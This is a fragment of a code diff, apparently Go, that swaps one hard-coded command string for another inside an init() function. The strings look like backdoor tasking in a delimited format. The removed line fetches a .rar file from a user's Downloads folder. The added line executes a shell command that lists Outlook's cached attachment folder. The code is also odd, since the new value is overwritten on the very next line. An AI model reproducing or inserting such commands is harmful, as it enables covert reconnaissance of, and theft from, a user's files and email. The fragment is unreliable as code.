@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`c:\Users\master\Downloads\2017.12.01.rar`^^_^^"
+                center = "^^_^^`exec`cd c:\Users\master\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\&&dir`^^_^^"
 		center = pos
 		
 		
